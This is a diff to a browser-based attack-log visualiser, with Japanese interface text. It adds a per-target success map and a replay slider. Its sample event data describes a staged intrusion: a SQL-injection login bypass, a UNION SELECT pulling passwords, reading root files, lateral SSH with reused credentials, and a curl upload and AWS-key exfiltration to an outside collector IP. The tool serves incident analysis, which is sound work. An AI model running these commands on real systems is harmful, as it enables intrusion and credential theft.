@@ -68,6 +68,26 @@ th{background:var(--surface2);position:sticky;top:0}
 .mono{font-family:ui-monospace,Menlo,Consolas,monospace;font-size:12px}
 .hide{display:none}
 .err{color:var(--exploit);font-size:13px;margin-top:8px}
+/* サイバービュー(ダーク固定): どこに対して何がOKだったか */
+.cyber{background:#0b1016;border:1px solid #1c2430;border-radius:12px;padding:16px;margin-top:6px}
+.cgrid{display:flex;flex-wrap:wrap;gap:10px}
+.cnode{min-width:84px;border-radius:10px;padding:8px 10px;background:#121a24;border:1px solid #223042;
+  font-family:ui-monospace,Menlo,Consolas,monospace;color:#cfe3ff;line-height:1.3}
+.cnode .cp{font-size:15px;font-weight:700}
+.cnode .ch{font-size:11px;color:#7f93a8}
+.cnode .ca{font-size:10px;margin-top:3px;letter-spacing:.02em}
+.cnode.ok-enum{border-color:#2a78d6;box-shadow:0 0 0 1px #2a78d6 inset}
+.cnode.ok-auth{border-color:#8a63d2;box-shadow:0 0 10px -2px #8a63d2,0 0 0 1px #8a63d2 inset}
+.cnode.ok-exploit{border-color:#ff5a5a;box-shadow:0 0 12px -2px #ff5a5a,0 0 0 1px #ff5a5a inset}
+.cnode.ok-post{border-color:#e8a13a;box-shadow:0 0 12px -2px #e8a13a,0 0 0 1px #e8a13a inset}
+.cnode.ok-pivot{border-color:#2fcf8e;box-shadow:0 0 12px -2px #2fcf8e,0 0 0 1px #2fcf8e inset}
+.cnode.ok-exfil{border-color:#ff5aa6;box-shadow:0 0 14px -1px #ff5aa6,0 0 0 1px #ff5aa6 inset}
+.cnode.blocked{opacity:.55;border-style:dashed}
+.cnode.probed{opacity:.6}
+.cnode.now{outline:2px solid #fff;outline-offset:1px}
+.cok{color:#4fe08a;font-weight:700} .cbad{color:#9fb0c3}
+.clegend{display:flex;flex-wrap:wrap;gap:12px;font-size:11px;color:#9fb0c3;margin-top:10px}
+.clegend b{display:inline-block;width:12px;height:12px;border-radius:3px;vertical-align:-1px}
 code{background:var(--surface2);border:1px solid var(--line);border-radius:5px;padding:0 5px;font-size:12px}
 </style>
 </head>
@@ -83,8 +103,9 @@ code{background:var(--surface2);border:1px solid var(--line);border-radius:5px;p
 
   <section id="loader">
     <h2>イベントログの読み込み</h2>
-    <p class="note">1行1イベントの JSON Lines(<code>{"time","src","host","port","phase","action","detail"}</code>)。
-      phase は enum/auth/exploit/post/pivot/exfil。ファイルを選ぶ・ドロップ・貼り付けのいずれでも。</p>
+    <p class="note">1行1イベントの JSON Lines(<code>{"time","src","host","port","phase","action","result","detail"}</code>)。
+      phase は enum/auth/exploit/post/pivot/exfil。result は成功/失敗(ok・accepted・200 / blocked・denied・403 等。省略時は成功扱い)。
+      ファイルを選ぶ・ドロップ・貼り付けのいずれでも。</p>
     <div id="drop">ここに JSONL をドロップ、または
       <label class="btn" style="display:inline-block">ファイルを選ぶ
         <input id="file" type="file" accept=".jsonl,.json,.log,.txt" multiple class="hide"></label>
@@ -100,6 +121,19 @@ code{background:var(--surface2);border:1px solid var(--line);border-radius:5px;p
   <div id="report" class="hide">
     <section><h2>サマリ</h2><div class="grid" id="kpis"></div>
       <div class="legend" id="legend"></div></section>
+    <section>
+      <h2>ターゲットマップ(どこに対して何を)</h2>
+      <p class="note">各ホスト:ポートに対して「到達した最も深いフェーズ」で色分け。濃いほど攻撃が通っている
+        (post/exfil=侵害)。<span class="mono">✓</span>=成功あり、点線=ブロック/失敗のみ。
+        スライダーを動かすと、その時点までに「今どこに対して何を行っているか」を再生できます。</p>
+      <div class="row" style="margin-bottom:6px">
+        <button class="btn" id="play">▶ 再生</button>
+        <input type="range" id="scrub" min="0" max="0" value="0" style="flex:1;min-width:200px">
+        <span id="scrublab" class="mono note" style="margin:0"></span>
+      </div>
+      <div class="cyber"><div class="cgrid" id="cyber"></div>
+        <div class="clegend" id="clegend"></div></div>
+    </section>
     <section><h2>フェーズ時系列(いつ・何を)</h2><div id="timeline"></div></section>
     <section><h2>ホスト別の行動(どこに・何を)</h2><div style="overflow:auto"><table id="byhost"></table></div></section>
     <section><h2>横展開(ピボット)の流れ</h2><div class="flow" id="flow"></div></section>
@@ -132,6 +166,16 @@ code{background:var(--surface2);border:1px solid var(--line);border-radius:5px;p
 
   function get(d){ for(var i=1;i<arguments.length;i++){ if(d[arguments[i]]!=null) return d[arguments[i]]; } return undefined; }
 
+  // 結果が成功(OK)か失敗(ブロック)かを判定。不明なら「実行された=OK」とみなす。
+  function parseOk(v){
+    if(v==null) return true;
+    if(v===true||v===false) return v;
+    var s=String(v).toLowerCase();
+    if(/(block|deny|denied|fail|error|refus|reject|401|403|404|500|✗|×)/.test(s)) return false;
+    if(/(ok|success|accept|pass|allow|200|201|204|✓|✔)/.test(s)) return true;
+    return true;
+  }
+
   function parseEvents(text){
     var evs=[];
     text.split(/\r?\n/).forEach(function(line){
@@ -147,6 +191,7 @@ code{background:var(--surface2);border:1px solid var(--line);border-radius:5px;p
         port:get(d,"port","dst_port","dport"),
         phase:normPhase(get(d,"phase","stage","tactic","kind")),
         action:get(d,"action","act","verb","method")||"",
+        ok:parseOk(get(d,"result","outcome","status","ok","success")),
         detail:get(d,"detail","message","msg","cmd","payload","url")||""
       });
     });
@@ -157,9 +202,59 @@ code{background:var(--surface2);border:1px solid var(--line);border-radius:5px;p
     return evs;
   }
 
+  var PHASE_RANK={enum:1,auth:2,exploit:3,pivot:3,post:4,exfil:5,other:0};
+  var curEvents=[], playTimer=null;
+
+  function targetKey(e){ return e.host + (e.port!=null?(":"+e.port):""); }
+
+  // n 件目までで、各ターゲット(host:port)に「何がOKだったか」を集計して描く。
+  function renderCyber(evs, n){
+    var upto=evs.slice(0, n), map={}, order=[];
+    upto.forEach(function(e){
+      var k=targetKey(e);
+      if(!map[k]){ map[k]={host:e.host,port:e.port,best:null,bestRank:-1,anyOk:false,anyBad:false,lastAction:""}; order.push(k); }
+      var m=map[k];
+      if(e.ok){ m.anyOk=true; var r=PHASE_RANK[e.phase]||0; if(r>m.bestRank){ m.bestRank=r; m.best=e.phase; } }
+      else m.anyBad=true;
+      m.lastAction=e.action||e.phase;
+    });
+    var nowKey = n>0 ? targetKey(evs[n-1]) : null;
+    var html=order.map(function(k){
+      var m=map[k];
+      var cls="cnode", label;
+      if(m.anyOk && m.best){ cls+=" ok-"+m.best; label=m.best; }
+      else if(m.anyBad){ cls+=" blocked"; label="blocked"; }
+      else { cls+=" probed"; label="probed"; }
+      if(k===nowKey) cls+=" now";
+      var portTxt = m.port!=null ? m.port : "—";
+      var okMark = m.anyOk ? '<span class="cok">✓'+esc(label)+'</span>' : '<span class="cbad">'+esc(label)+'</span>';
+      return '<div class="'+cls+'" title="'+esc(k+" / "+label)+'">'
+        +'<div class="cp">'+esc(portTxt)+'</div><div class="ch">'+esc(m.host)+'</div>'
+        +'<div class="ca">'+okMark+'</div></div>';
+    }).join("");
+    $("#cyber").innerHTML=html||'<span class="note" style="color:#9fb0c3">(まだイベントがありません)</span>';
+    $("#clegend").innerHTML=
+      '<span><b style="background:#2a78d6"></b> 探索(enum)</span>'
+      +'<span><b style="background:#8a63d2"></b> 認証(auth)</span>'
+      +'<span><b style="background:#ff5a5a"></b> exploit</span>'
+      +'<span><b style="background:#e8a13a"></b> post(侵害)</span>'
+      +'<span><b style="background:#2fcf8e"></b> pivot</span>'
+      +'<span><b style="background:#ff5aa6"></b> exfil(持出)</span>'
+      +'<span>点線=ブロック/失敗のみ ・ ✓=成功あり</span>';
+  }
+
+  function updateScrub(n){
+    renderCyber(curEvents, n);
+    var e = n>0 ? curEvents[n-1] : null;
+    $("#scrublab").textContent = e ? (n+"/"+curEvents.length+"  "+(e.time||("#"+e.i))+"  "+targetKey(e)+"  "+e.phase+(e.ok?" ✓":" ✗")) : ("0/"+curEvents.length);
+  }
+
   function render(evs){
     if(!evs.length){ showErr("有効なイベントがありませんでした。"); return; }
     clrErr();
+    curEvents=evs;
+    var sc=$("#scrub"); sc.max=evs.length; sc.value=evs.length;
+    renderCyber(evs, evs.length); updateScrub(evs.length);
     var hosts=[], seenH={}, phaseCount={};
     evs.forEach(function(e){ if(!seenH[e.host]){seenH[e.host]=1;hosts.push(e.host);} phaseCount[e.phase]=(phaseCount[e.phase]||0)+1; });
     var times=evs.filter(function(e){return e.tnum!=null;}).map(function(e){return e.tnum;});
@@ -239,16 +334,30 @@ code{background:var(--surface2);border:1px solid var(--line);border-radius:5px;p
   $("#paste").addEventListener("input",function(){ var v=this.value.trim(); if(v.length>1) loadText(v); });
   $("#clear").addEventListener("click",function(){ $("#paste").value=""; $("#report").classList.add("hide"); clrErr(); });
 
+  // サイバービューの再生(スクラブ)
+  $("#scrub").addEventListener("input",function(){ updateScrub(parseInt(this.value,10)||0); });
+  $("#play").addEventListener("click",function(){
+    var btn=this;
+    if(playTimer){ clearInterval(playTimer); playTimer=null; btn.textContent="▶ 再生"; return; }
+    var sc=$("#scrub"); if(parseInt(sc.value,10)>=curEvents.length) sc.value=0;
+    btn.textContent="⏸ 停止";
+    playTimer=setInterval(function(){
+      var v=parseInt(sc.value,10)+1; sc.value=v; updateScrub(v);
+      if(v>=curEvents.length){ clearInterval(playTimer); playTimer=null; btn.textContent="▶ 再生"; }
+    }, 650);
+  });
+
   // サンプル(このリポジトリのシナリオを模した多段攻撃: SQLi認証バイパス→事後→横展開→持ち出し)
   var SAMPLE=[
-    '{"time":"2026-12-23T07:30:00Z","src":"178.38.169.222","host":"prod-web-01","port":443,"phase":"enum","action":"scan","detail":"nuclei: exposed ports / tech fingerprint"}',
-    '{"time":"2026-12-23T07:34:12Z","src":"178.38.169.222","host":"prod-web-01","port":443,"phase":"enum","action":"GET","detail":"/api/v1/users"}',
-    '{"time":"2026-12-23T07:34:14Z","src":"178.38.169.222","host":"prod-web-01","port":443,"phase":"auth","action":"login","detail":"username=admin\'' + ' -- (SQLi auth bypass)"}',
-    '{"time":"2026-12-23T07:40:00Z","src":"178.38.169.222","host":"prod-web-01","port":443,"phase":"exploit","action":"sqli","detail":"UNION SELECT username,password FROM users"}',
-    '{"time":"2026-12-23T07:48:16Z","src":"178.38.169.222","host":"prod-web-01","port":2022,"phase":"post","action":"exec","detail":"cat /root/runbook.txt | head -3"}',
-    '{"time":"2026-12-23T07:49:13Z","src":"prod-web-01","host":"api","port":8000,"phase":"pivot","action":"ssh","detail":"lateral move prod-web-01 -> api (reused creds)"}',
-    '{"time":"2026-12-23T07:49:48Z","src":"api","host":"api","port":8000,"phase":"post","action":"cmd","detail":"curl -s -d @/var/backups/... "}',
-    '{"time":"2026-12-23T07:52:00Z","src":"api","host":"91.222.1.5","port":9001,"phase":"exfil","action":"POST","detail":"exfil to collector :9001 (aws_key...)"}'
+    '{"time":"2026-12-23T07:30:00Z","src":"178.38.169.222","host":"prod-web-01","port":443,"phase":"enum","action":"scan","result":"ok","detail":"nuclei: exposed ports / tech fingerprint"}',
+    '{"time":"2026-12-23T07:32:00Z","src":"178.38.169.222","host":"prod-web-01","port":22,"phase":"auth","action":"ssh-login","result":"403 blocked","detail":"root login refused (key only)"}',
+    '{"time":"2026-12-23T07:34:12Z","src":"178.38.169.222","host":"prod-web-01","port":443,"phase":"enum","action":"GET","result":"200","detail":"/api/v1/users"}',
+    '{"time":"2026-12-23T07:34:14Z","src":"178.38.169.222","host":"prod-web-01","port":443,"phase":"auth","action":"login","result":"accepted","detail":"username=admin -- (SQLi auth bypass)"}',
+    '{"time":"2026-12-23T07:40:00Z","src":"178.38.169.222","host":"prod-web-01","port":443,"phase":"exploit","action":"sqli","result":"ok","detail":"UNION SELECT username,password FROM users"}',
+    '{"time":"2026-12-23T07:48:16Z","src":"178.38.169.222","host":"prod-web-01","port":2022,"phase":"post","action":"exec","result":"ok","detail":"cat /root/runbook.txt | head -3"}',
+    '{"time":"2026-12-23T07:49:13Z","src":"prod-web-01","host":"api","port":8000,"phase":"pivot","action":"ssh","result":"accepted","detail":"lateral move prod-web-01 -> api (reused creds)"}',
+    '{"time":"2026-12-23T07:49:48Z","src":"api","host":"api","port":8000,"phase":"post","action":"cmd","result":"ok","detail":"curl -s -d @/var/backups/..."}',
+    '{"time":"2026-12-23T07:52:00Z","src":"api","host":"91.222.1.5","port":9001,"phase":"exfil","action":"POST","result":"ok","detail":"exfil to collector :9001 (aws_key...)"}'
   ].join("\n");
   $("#sample").addEventListener("click",function(){ loadText(SAMPLE); });
 })();
